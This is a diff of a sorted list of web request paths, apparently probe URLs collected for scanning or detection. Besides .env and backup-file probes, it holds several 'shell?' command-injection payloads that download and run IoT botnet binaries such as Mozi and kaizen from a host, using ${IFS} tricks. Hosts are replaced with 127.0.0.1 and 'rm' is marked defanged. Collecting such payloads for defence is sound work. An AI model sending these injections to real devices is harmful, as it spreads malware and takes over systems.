@@ -8374,6 +8374,7 @@ shared/%2eenv
 shared/.env.jpg
 shared/sendgrid.env
 shell?`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}mvpower;`
+shell?cd+/tmp;wget+http://127.0.0.1:13751/panel.sh+-O-|+sh
 shell?cmd=cd+/tmp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp
 shibboleth/%2eenv
 shibboleth/.env
@@ -12942,7 +12943,6 @@ shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:45884/Mozi.a;chmod+777+Mozi.a;
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:51758/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;rm_DEFANGED+*;wget+http://127.0.0.1:55843/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws
 shell?cd+/tmp;wget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws&&exit;wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm+-O+.k&&chmod+777+.k&&./.k+selfrep.jaws
-shell?cd+/tmp;wget+http://127.0.0.1:13751/panel.sh+-O-|+sh
 site-backup.zip?v=18e6211c4ee12c48
 site.zip?v=18e6211c5dadc151
 site/.env?v=18e6211266a83631
